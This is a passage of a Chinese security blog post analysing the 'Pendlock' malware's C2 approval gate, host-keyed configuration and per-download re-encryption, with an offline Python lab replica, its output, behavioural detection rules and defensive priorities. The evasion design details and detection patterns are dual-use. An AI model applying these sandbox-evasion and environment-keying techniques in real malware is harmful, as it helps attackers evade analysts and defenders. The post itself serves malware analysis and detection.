-<p><strong>第二层，C2 审批闸门。</strong> stager 把主机指纹（计算机名、AD 域、PID、宿主进程名，英国版还加了 MAC）用 AES-256-GCM 加密后塞进  <code>d</code>  字段， <code>fp</code>  其实是 build ID（AES key 的 SHA-256 前 16 位 hex）。C2 的回复只有四种： <code>pending</code> （≤256 字节，睡 14.6~25.4 秒再问，实现是  <code>14600 + rand() % 10801</code>  毫秒）、 <code>denied</code> （退出）、大于 256 字节（才是加密载荷）、其他（重试，连续三次失败后重新解析域名）。沙箱跑 stager 只能拿到 endless pending 或者 denied。</p>
-<p><strong>第三层，植入体绑单机。</strong> 配置块是 1024 字节，AES-128-ECB 加密，key 拆成  <code>CONFIG_KEY_PART_0</code> ~ <code>3</code>  四个 dword 放在  <code>.text</code>  段里，解密后开头是  <code>DE C0 AD DE BE EF CA FE</code> 。偏移  <code>0x23C</code>  是 keying 模式（0 关闭、1 计算机名、2 首块网卡 MAC 小写 12 位 hex、3 DNS 域）， <code>0x240</code>  存 32 字节 SHA-256 期望值。不匹配就  <code>ExitProcess(0)</code> ，在任何规避代码和网络代码之前。v2.5.3 相比 v2.5.2，1,243 个函数里 1,240 个完全一样，只多了两个新函数和改了一处启动调用 —— 加这把锁的成本极低。</p>
-<p><strong>第四层，每次下载重加密。</strong> Bitdefender 隔半小时从活 C2 取了两次载荷，两份文件除了加密配置块和解它的 key 之外完全一致。C2 每次现生成随机 key 重封装配置，所以同主机两次下载的哈希必然不同，哈希共享情报直接失效。</p>
-<div class="note warning">
-<p>第四层不是锁。key 跟着文件一起发，谁拿到文件都能解开配置 —— 它挡的是「同一个哈希传给下一个受害者」，不是「拿到副本的人运行它」。真正让副本失效的是第一层和第三层。</p>
-</div>
-<h2 id="本地复刻把四层压进一个脚本"><a class="anchor" href="#本地复刻把四层压进一个脚本">#</a> 本地复刻：把四层压进一个脚本</h2>
-<p>公开报告把协议和字段都给全了，我照着在 Linux 上写了个 160 行的实验脚本，不联网、不碰任何真实样本，只验证每一层的判定逻辑和量化表现。核心就是三段： <code>loader_build/loader_open</code>  做域锁， <code>seal_config/implant_run</code>  做主机名锁， <code>C2.poll</code>  做闸门和重加密。</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">loader_open</span>(<span class="params">blob: bytes, domain: str</span>) -&gt; bytes | <span class="keyword">None</span>:</span></span><br><span class="line">    salt, want, ct = blob[:<span class="number">16</span>], blob[<span class="number">16</span>:<span class="number">48</span>], blob[<span class="number">48</span>:]</span><br><span class="line">    <span class="keyword">if</span> sha256(domain.encode()) != want:      <span class="comment"># 不匹配就安静返回</span></span><br><span class="line">        <span class="keyword">return</span> <span class="literal">None</span></span><br><span class="line">    kh = sha256(domain.encode() + salt)</span><br><span class="line">    dec = Cipher(algorithms.AES(kh[:<span class="number">16</span>]), modes.CBC(kh[<span class="number">16</span>:<span class="number">32</span>])).decryptor()</span><br><span class="line">    pt = dec.update(ct) + dec.finalize()</span><br><span class="line">    <span class="keyword">return</span> pt[:-pt[<span class="number">-1</span>]]</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">implant_run</span>(<span class="params">pkg: dict</span>) -&gt; int:</span></span><br><span class="line">    key = bytes.fromhex(pkg[<span class="string">&quot;key&quot;</span>])</span><br><span class="line">    dec = Cipher(algorithms.AES(key), modes.ECB()).decryptor()</span><br><span class="line">    raw = dec.update(bytes.fromhex(pkg[<span class="string">&quot;cfg_ct&quot;</span>])) + dec.finalize()</span><br><span class="line">    cfg = json.loads(raw.rstrip(<span class="string">b&quot;\x00&quot;</span>))</span><br><span class="line">    mode = cfg[<span class="string">&quot;keying_mode&quot;</span>]                     <span class="comment"># 1=主机名 2=MAC 3=域</span></span><br><span class="line">    got = sha256(host_value(mode)).hex()</span><br><span class="line">    <span class="keyword">if</span> <span class="keyword">not</span> hmac.compare_digest(got, cfg[<span class="string">&quot;sealed&quot;</span>]):</span><br><span class="line">        <span class="keyword">return</span> <span class="number">3</span>                                  <span class="comment"># 对应 ExitProcess(0) 之前退出</span></span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span></span><br></pre></td></tr></table></figure>
-<p>闸门部分照着报告里的时序写： <code>pending</code>  时真的睡  <code>14.6 + rand(0,10.8)</code>  秒， <code>denied</code>  直接返回，批准后每次生成新的 32 字节 AES-GCM key 重封装。</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock1</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock2</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py gate</span><br></pre></td></tr></table></figure>
-<p>跑出来的结果（本机实测，原样粘贴）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[lock1] blob=640B  sha256=9b64e5081888119c</span><br><span class="line">[lock1] open in  corp.example.internal: OK</span><br><span class="line">[lock1] open in  lab.local: None (静默退出)</span><br><span class="line">[lock2] host=WS-0421 本机跑 -&gt; exit=0</span><br><span class="line">[lock2] 复制到 OTHER-PC -&gt; exit=3</span><br><span class="line">[lock2] mode2(MAC) exit=0  mode3(domain) exit=0</span><br><span class="line">[lock2] mode3 换域 wrong.local -&gt; exit=3</span><br><span class="line">[gate] sandbox init -&gt; &#123;&quot;status&quot;: &quot;pending&quot;&#125;</span><br><span class="line">[gate] sandbox poll #1 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (23.5s)</span><br><span class="line">[gate] sandbox poll #2 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (38.4s)</span><br><span class="line">[gate] approved payload1=2179B sha256=ccdbc5f9efa1a64a</span><br><span class="line">[gate] approved payload2=2179B sha256=d4ea203d278e9907</span><br><span class="line">[gate] same-hash? False</span><br><span class="line">[gate] payload1/payload2 内层配置相同? True  外层 key 不同? True</span><br><span class="line">[gate] payload1 本机跑 exit=0  payload2 本机跑 exit=0</span><br><span class="line">[gate] payload1 拷到 OTHER-PC exit=3</span><br></pre></td></tr></table></figure>
-<p>几个数字值得记一下：沙箱两次轮询实际耗了 23.5 秒和 38.4 秒（每轮随机 14.6~25.4 秒，加上脚本开销）；同主机两次下载哈希分别是  <code>ccdbc5f9…</code>  和  <code>d4ea203d…</code> ，内层配置字节完全一致，只有外层 key 换了；两份在本机都返回 0，拷到  <code>OTHER-PC</code>  都返回 3。整个实验从写到跑完不到 10 分钟，说明这套「闸门 + 环境密钥」的工程门槛并不高，麻烦的是前期情报（目标内部域名）和投递。</p>
-<h2 id="踩到的坑"><a class="anchor" href="#踩到的坑">#</a> 踩到的坑</h2>
-<ol>
-<li><strong>哈希大小写。</strong> Windows 的  <code>GetComputerNameW</code>  返回的计算机名通常是大写，我的脚本一开始拿  <code>socket.gethostname()</code>  的小写值去比对，同一台机器直接 exit=3。做样本分析时如果复算 keying 哈希对不上，先怀疑大小写和编码，再怀疑 keying 模式。</li>
-<li><strong>判载荷看长度，不看内容。</strong> 报告写得很清楚：HTTP 200 且响应 ≤256 字节，才去看里面是不是  <code>pending</code> / <code>denied</code> ；超过 256 字节直接当载荷。反过来写解析器，把 JSON 解析成功当判据，遇到畸形载荷会走错分支。</li>
-<li><strong> <code>pending</code>  的阈值和重试。</strong>  <code>14600 + rand() % 10801</code>  毫秒意味着 15~25 秒一轮，连续三次失败后丢弃缓存的 C2 地址重新解析域名。沙箱如果只等 60 秒就下结论「无外联」，会漏掉后面几轮。</li>
-<li><strong>第四层不是锁。</strong> 我在实验里专门打了  <code>内层配置相同? True</code>  这一行：同主机两份载荷都能跑，说明重加密只改变文件哈希。看到「每次哈希不同」就以为副本无法运行，是误读。</li>
-<li><strong>反射加载后的头部擦除。</strong> stager 映射 DLL 后会抹掉 PE 头，内存扫描按 MZ/PE 特征找模块会漏；报告里的猎杀建议是盯行为，不是盯内存镜像。</li>
-</ol>
-<h2 id="别追哈希追行为"><a class="anchor" href="#别追哈希追行为">#</a> 别追哈希，追行为</h2>
-<p>报告末尾那句判断很实在：攻击者能把每个副本都改掉，改不掉的是「必须先创建宿主进程、必须先连 C2」。我按这个思路写了个小脚本  <code>hunt_pendlock.py</code> ，把六条行为规则挂到 JSONL 事件流上，用 10 条合成事件（4 条正常、6 条恶意）跑了一遍：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[S1] 2026-10-13T11:57:02Z host=srv-bak01 服务安装指向 Users\Public 下的 cmd 启动</span><br><span class="line">[S6] 2026-10-13T11:57:02Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line">[S2] 2026-10-13T11:57:04Z host=srv-bak01 msiexec 以挂起且无 /i /x 参数启动（sacrificial process）</span><br><span class="line">[S4] 2026-10-13T11:57:05Z host=srv-bak01 服务器直接向 1.1.1.1 / 8.8.8.8 发 53 端口 DNS</span><br><span class="line">[S5] 2026-10-13T11:57:06Z host=srv-bak01 SDK 伪装 UA 打 /api/v2/sdk/init</span><br><span class="line">[S3] 2026-10-13T12:20:44Z host=srv-ita02 wsmprovhost 不带 -Embedding 启动</span><br><span class="line">[S6] 2026-10-13T12:21:10Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line"></span><br><span class="line">scanned=10 hits=7</span><br></pre></td></tr></table></figure>
-<p>4 条正常事件（ <code>svchost.exe -k netsvcs</code>  服务、 <code>explorer.exe</code>  启动、内网 DNS、普通浏览器 UA）零命中，6 条恶意事件命中 7 次（S1 和 S6 同时命中同一条服务安装）。规则不依赖文件哈希、域名或 UA 的完整值，换 build、换 CloudFront 域名都还在。</p>
-<div class="note info">
-<p>六条规则对应的事件源：Sysmon EID 1（进程创建，看  <code>suspended</code> 、命令行里有没有  <code>/i</code> 、 <code>-Embedding</code> ）、EID 13 注册表（服务项）、Windows System 日志 7045（服务安装，配合「10 秒内删除」的时间窗）、Sysmon EID 22（DNS 查询，看目标服务器是不是直连 1.1.1.1/8.8.8.8）、TLS 代理日志（ <code>WorkspaceCloud-SDK/4.2.1</code> 、 <code>/api/v2/sdk/init</code> ）。</p>
-</div>
-<h2 id="防守侧优先级"><a class="anchor" href="#防守侧优先级">#</a> 防守侧优先级</h2>
-<p>报告给的几条建议按投入产出排一遍：</p>
-<ol>
-<li><strong>拦「牺牲进程」行为，不拦文件。</strong> 新创建的系统进程处于挂起态、缺少常规参数（ <code>msiexec</code>  没有  <code>/i</code>  或  <code>/x</code> 、 <code>wsmprovhost</code>  没有  <code>-Embedding</code> ），随后发起外联 —— 英国版是  <code>msiexec.exe</code> ，意大利版是  <code>wsmprovhost.exe</code> 。误报点在于正常安装也会用  <code>msiexec</code> ，先把软件分发工具的行为基线跑出来。</li>
-<li><strong>短命服务 + Public 目录批处理。</strong>  <code>gethostsystem</code>  这类提权会在几秒内创建服务、执行  <code>C:\Users\Public</code>  下的  <code>.bat</code> 、再删掉服务。7045 事件里看到  <code>ImagePath</code>  指向  <code>cmd.exe</code>  加 Public 目录批处理，直接告警。</li>
-<li><strong>服务器出站 DNS 收口。</strong> stager 自己解析域名，顺序是缓存 → 直连 1.1.1.1/8.8.8.8 的 UDP 53 → DoH → 系统解析器。把服务器出站 DNS 强制走内网解析器，能把这条路径逼到可记录的日志里。</li>
-<li><strong>留内存和全流量。</strong> 所有样本共用一个静态 PSK（Bitdefender 没公开值），内层 AES-GCM 的 key 由 HKDF-SHA256 从 PSK 派生，salt 是  <code>c2-framework-psk-salt-v1</code> 、info 是  <code>c2-encryption-key</code> 。外层 TLS 能解开的话，内层理论上可以离线解 —— 这属于事后取证手段，不是控制措施。</li>
-<li><strong>备份服务器按域控的待遇打补丁和监控。</strong> 英国那条链的命令就是从备份服务器发出来的。这类机器挂着全网凭据，管理口应收进管理员网段。</li>
-<li><strong>IOC 当参考，不当判据。</strong> 公开 IOC 在 Bitdefender 的  <code>malware-ioc</code>  仓库  <code>2026_12-pendlock-iocs.csv</code> ，包含哈希和 build ID；但既然每个副本哈希都不同，IOC 主要用来回溯日志，不是拦截依据。</li>
-</ol>
-<div class="note success">
-<p>可量化的结论：loader 18,944 字节、unknown.ico 154 KB、stager 约 200 KB、implant 515 KB / 40 条命令、3 个 loader 版本 / 9 天、pending 间隔 14.6~25.4 秒、载荷阈值 256 字节、配置块 1,024 字节、keying 模式 4 种、HKDF 输出 32 字节 AES-256-GCM key。行为规则 6 条，10 条合成事件命中 7 次、4 条正常事件零误报。</p>
-</div>
-]]></content>
-      <categories>
-        <category>安全研究</category>
-      </categories>
-      <tags>
-        <tag>Pendlock</tag>
-        <tag>免杀对抗</tag>
-        <tag>环境密钥</tag>
-        <tag>恶意代码分析</tag>
       </tags>
   </entry>
 </search>
